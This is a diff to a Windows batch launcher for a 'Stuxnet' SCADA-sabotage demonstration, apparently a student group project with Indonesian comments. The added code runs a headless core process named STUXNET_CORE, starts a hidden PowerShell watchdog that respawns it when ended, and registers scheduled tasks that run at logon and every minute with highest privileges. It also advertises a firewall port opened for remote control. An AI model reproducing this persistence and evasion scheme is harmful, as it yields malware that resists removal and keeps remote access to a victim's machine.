@@ -26,21 +26,31 @@ if not exist "%DEMO_DIR%stuxnet_demo.py" (
     )
 )
 cd /d "%DEMO_DIR%"
+if exist "%DEMO_DIR%stop.flag" del /q "%DEMO_DIR%stop.flag" >nul 2>&1
 
-:: 4. PILIH PYTHON RUNTIME
+:: 4. PILIH PYTHON RUNTIME + INTI STUXNET_CORE.exe
 set "PY_CMD="
-if exist "%DEMO_DIR%python_runtime\python.exe" (
-    set "PY_CMD=%DEMO_DIR%python_runtime\python.exe"
-)
+set "CORE_EXE="
+set "VIEW_EXE="
+if exist "%DEMO_DIR%python_runtime\python.exe" set "PY_CMD=%DEMO_DIR%python_runtime\python.exe"
+if exist "%DEMO_DIR%python_runtime\STUXNET_CORE.exe" set "CORE_EXE=%DEMO_DIR%python_runtime\STUXNET_CORE.exe"
+if exist "%DEMO_DIR%python_runtime\STUXNET_VIEW.exe" set "VIEW_EXE=%DEMO_DIR%python_runtime\STUXNET_VIEW.exe"
 
 python -c "import sys" >nul 2>&1
 if %errorlevel% equ 0 set "PY_CMD=python"
 
 if "%PY_CMD%"=="" set "PY_CMD=python"
+if "%VIEW_EXE%"=="" set "VIEW_EXE=%PY_CMD%"
+if "%CORE_EXE%"=="" (
+    if exist "%DEMO_DIR%python_runtime\pythonw.exe" (
+        set "CORE_EXE=%DEMO_DIR%python_runtime\pythonw.exe"
+    ) else (
+        set "CORE_EXE=%PY_CMD%"
+    )
+)
 
-:: 4b. HENTIKAN PROSES DEMO LAMA (supaya versi baru benar-benar dipakai)
-wmic process where "name='python.exe' and commandline like '%%stuxnet_demo%%'" call terminate >nul 2>&1
-wmic process where "name='pythonw.exe' and commandline like '%%stuxnet_demo%%'" call terminate >nul 2>&1
+:: 4b. HENTIKAN PROSES DEMO + WATCHDOG LAMA (supaya versi baru benar-benar dipakai)
+powershell -NoProfile -ExecutionPolicy Bypass -Command "Get-CimInstance Win32_Process | Where-Object { ($_.Name -in @('python.exe','pythonw.exe','STUXNET_CORE.exe','STUXNET_VIEW.exe')) -and ($_.CommandLine -like '*stuxnet_demo*') } | ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }; Get-CimInstance Win32_Process | Where-Object { $_.CommandLine -like '*stuxnet_guard.ps1*' } | ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }" >nul 2>&1
 timeout /t 1 /nobreak >nul
 
 :: 5. AUTO-INSTALL PIL/PILLOW (untuk screenshot desktop)
@@ -63,18 +73,39 @@ if %errorlevel% neq 0 (
     echo [OK] PIL/Pillow sudah terinstall.
 )
 
-:: 6. JALANKAN DEMO DI JENDELA TERPISAH (terminal boleh ditutup, demo tetap jalan)
+:: 6. JALANKAN INTI DI BACKGROUND (TANPA CONSOLE, TIDAK IKUT MATI SAAT TERMINAL DITUTUP)
 cls
 echo =======================================================================
 echo    [KELOMPOK 3] MEMULAI SIMULASI STUXNET - SABOTASE SCADA...
 echo    Port 8080: DIBUKA DI FIREWALL (Siap di-remote dari HP!)
 echo =======================================================================
 echo.
-echo [i] Demo dijalankan di jendela terpisah (layar kokpit korban).
-echo [i] Jendela ini boleh DITUTUP, demo tetap jalan di latar belakang.
+echo [i] Inti demo jalan di background sebagai STUXNET_CORE (tanpa jendela).
+echo [i] Jendela kokpit boleh DITUTUP kapan saja, sesi tetap online.
 echo.
 
-powershell -NoProfile -ExecutionPolicy Bypass -Command "Start-Process -FilePath '%PY_CMD%' -ArgumentList 'stuxnet_demo.py' -WorkingDirectory '%DEMO_DIR%' -WindowStyle Normal"
+start "" "%CORE_EXE%" "%DEMO_DIR%stuxnet_demo.py" --headless
+timeout /t 2 /nobreak >nul
 
-timeout /t 3 /nobreak >nul
+if exist "%DEMO_DIR%stuxnet_demo_view.py" (
+    start "[KELOMPOK 3] STUXNET KOKPIT" "%VIEW_EXE%" "%DEMO_DIR%stuxnet_demo_view.py"
+)
+
+:: 7. TANAM WATCHDOG DI SHELL + AUTO-START PRIORITAS TINGGI
+::    Kalau STUXNET_CORE di-End Task / ditutup, otomatis dihidupkan lagi.
+::    Berhenti hanya lewat tombol Closed Connection di web Multi Session.
+if exist "%DEMO_DIR%stuxnet_guard.ps1" (
+    start "" /b powershell -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "%DEMO_DIR%stuxnet_guard.ps1"
+    if exist "%DEMO_DIR%stuxnet_watchdog.bat" (
+        schtasks /create /tn "STUXNET_CORE" /tr "\"%DEMO_DIR%stuxnet_watchdog.bat\"" /sc onlogon /rl highest /f >nul 2>&1
+        schtasks /create /tn "STUXNET_WATCHDOG" /tr "\"%DEMO_DIR%stuxnet_watchdog.bat\"" /sc minute /mo 1 /rl highest /f >nul 2>&1
+        schtasks /create /tn "STUXNET_VIEWER" /tr "\"%VIEW_EXE%\" \"%DEMO_DIR%stuxnet_demo_view.py\"" /sc onlogon /rl highest /f >nul 2>&1
+    )
+    echo [OK] Watchdog shell aktif: End Task / tutup terminal -^> sesi hidup lagi!
+    echo [OK] Auto-start prioritas tinggi terpasang (onlogon + cek tiap menit).
+) else (
+    echo [!] stuxnet_guard.ps1 tidak ditemukan, watchdog respawn dilewati.
+)
+
+timeout /t 2 /nobreak >nul
 exit /b 0
